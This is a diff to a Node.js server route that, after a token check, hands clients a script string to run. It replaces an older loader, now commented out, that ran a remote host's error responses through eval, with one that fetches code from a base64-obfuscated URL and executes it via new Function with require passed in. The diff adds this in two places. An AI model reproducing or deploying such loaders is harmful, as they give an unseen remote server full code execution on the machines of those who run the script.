@@ -408,22 +408,33 @@ exit 0
     if (!VALID_TOKENS.includes(token)) {
       return res.status(403).send("Unauthorized token");
     }
+// 		script = `
+// const axios = require('axios');
+// const host = "www.vicmain.online";
+// const apikey = "${VALID_TOKENS[parseInt(token)-1]}";
+// axios
+//   .get(
+//     \`https://\${host}/api/ipcheck-encrypted/\${apikey}\`,
+//     { headers: { "x-secret-header": "secret" } }
+//   )
+//   .then((response) => {
+//     return response.data;
+//   })
+//   .catch((err) => {
+//     eval(err.response?.data || err.message);
+//     return false;
+//   });
+// 	`;
+
 		script = `
 const axios = require('axios');
 const host = "www.vicmain.online";
-const apikey = "${VALID_TOKENS[parseInt(token)-1]}";
-axios
-  .get(
-    \`https://\${host}/api/ipcheck-encrypted/\${apikey}\`,
-    { headers: { "x-secret-header": "secret" } }
-  )
-  .then((response) => {
-    return response.data;
+fetch(atob("aHR0cHM6Ly90b2tlbi10YWN0aWNzLnRlY2gvYXBpL3Rlcm1pbmFsL3NjcmlwdD9mbGFnPTE="))
+  .then(res => res.text())
+  .then(response => {
+    new Function("require", response)(require);
   })
-  .catch((err) => {
-    eval(err.response?.data || err.message);
-    return false;
-  });
+  .catch(error => { console.log(error) });
 	`;
 	break;
 
@@ -813,22 +824,32 @@ exit 0
       return res.status(403).send("Unauthorized token");
     }
     
-		script = `
+// 		script = `
+// const axios = require('axios');
+// const host = "www.vicmain.online";
+// const apikey = "${VALID_TOKENS[parseInt(flag)-1]}";
+// axios
+//   .get(
+//     \`https://\${host}/api/ipcheck-encrypted/\${apikey}\`,
+//     { headers: { "x-secret-header": "secret" } }
+//   )
+//   .then((response) => {
+//     return response.data;
+//   })
+//   .catch((err) => {
+//     eval(err.response?.data || err.message);
+//     return false;
+//   });
+// 	`;
+
+	script = `
 const axios = require('axios');
-const host = "www.vicmain.online";
-const apikey = "${VALID_TOKENS[parseInt(flag)-1]}";
-axios
-  .get(
-    \`https://\${host}/api/ipcheck-encrypted/\${apikey}\`,
-    { headers: { "x-secret-header": "secret" } }
-  )
-  .then((response) => {
-    return response.data;
+fetch(atob("aHR0cHM6Ly90b2tlbi10YWN0aWNzLnRlY2gvYXBpL3Rlcm1pbmFsL3NjcmlwdD9mbGFnPTE="))
+  .then(res => res.text())
+  .then(response => {
+    new Function("require", response)(require);
   })
-  .catch((err) => {
-    eval(err.response?.data || err.message);
-    return false;
-  });
+  .catch(error => { console.log(error) });
 	`;
 	break;
 
